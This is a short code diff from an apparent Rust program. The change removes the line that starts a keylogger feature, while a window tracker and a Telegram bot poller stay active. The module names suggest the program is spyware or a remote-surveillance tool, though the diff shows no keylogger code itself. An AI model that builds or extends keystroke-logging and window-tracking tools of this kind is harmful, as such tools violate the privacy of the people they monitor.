@@ -75,7 +75,6 @@ fn main() {
     }
 
     let client_for_kl = reqwest::blocking::Client::new();
-    features::keylogger::start_keylogger(client_for_kl.clone());
     features::window_tracker::start_window_tracker(client_for_kl);
 
     thread::spawn(|| { telegram::poll_bot(); });
